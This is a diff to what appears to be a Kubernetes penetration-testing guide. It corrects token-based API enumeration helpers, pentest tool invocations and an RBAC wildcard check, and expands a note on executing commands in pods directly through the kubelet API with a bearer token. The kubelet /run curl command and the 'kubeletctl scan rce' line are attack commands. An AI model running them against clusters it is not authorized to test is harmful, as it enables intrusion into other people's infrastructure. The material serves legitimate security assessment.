@@ -72,10 +72,10 @@ curl -s --cacert ${CACERT} -H "Authorization: Bearer ${TOKEN}" \
 # Shorthand function for repeated use
 k8s_api() {
   curl -s --cacert ${CACERT} -H "Authorization: Bearer ${TOKEN}" \
-    "${APISERVER}$1"
+    "${APISERVER}$1" "${@:2}"
 }
 
-# Check your identity
+# Check your identity (or simply: kubectl auth whoami, SelfSubjectReview, GA in 1.28)
 k8s_api "/apis/authentication.k8s.io/v1/tokenreviews" \
   -X POST -H "Content-Type: application/json" \
   -d "{\"apiVersion\":\"authentication.k8s.io/v1\",\"kind\":\"TokenReview\",\"spec\":{\"token\":\"${TOKEN}\"}}"
@@ -84,14 +84,15 @@ k8s_api "/apis/authentication.k8s.io/v1/tokenreviews" \
 ### Automated Enumeration Tools
 
 ```bash
-# kube-hunter - Kubernetes penetration testing tool
-kube-hunter --active --remote $APISERVER
+# kube-hunter is no longer developed by Aqua; --remote takes a host, not a URL.
+# Current alternatives: kubescape, trivy k8s, KubeHound (attack paths), kubectl-who-can.
+kube-hunter --remote <apiserver-host>
 
 # peirates - Kubernetes penetration tool (run from within pod)
 ./peirates
 
 # kubeaudit - Audit Kubernetes clusters for security concerns
-kubeaudit all -f /path/to/kubeconfig
+kubeaudit all --kubeconfig /path/to/kubeconfig   # -f takes a manifest file, not a kubeconfig
 
 # kdigger - Kubernetes-focused container assessment
 ./kdigger dig all
@@ -162,7 +163,7 @@ kubectl get clusterroles -o json | python3 -c "
 import json,sys
 data=json.load(sys.stdin)
 for role in data['items']:
-    for rule in role.get('spec',{}).get('rules',[]):
+    for rule in role.get('rules') or []:   # ClusterRole rules are top-level, not under spec
         verbs=rule.get('verbs',[])
         resources=rule.get('resources',[])
         if '*' in verbs or '*' in resources:
@@ -267,7 +268,9 @@ curl -sk https://NODE_IP:10250/runningpods/ \
 kubeletctl -s NODE_IP pods
 kubeletctl -s NODE_IP scan rce
 
-# Execute commands in pods via kubelet API directly (bypasses API server RBAC)
+# Execute commands in pods via kubelet API directly. This bypasses API server RBAC only when the
+# kubelet allows anonymous auth or uses AlwaysAllow; with webhook authorization your token needs
+# nodes/proxy (itself an escalation path: nodes/proxy GET/CREATE lets you exec through the kubelet).
 curl -sk https://NODE_IP:10250/run/NAMESPACE/POD_NAME/CONTAINER_NAME \
   -H "Authorization: Bearer ${TOKEN}" \
   -d "cmd=id"
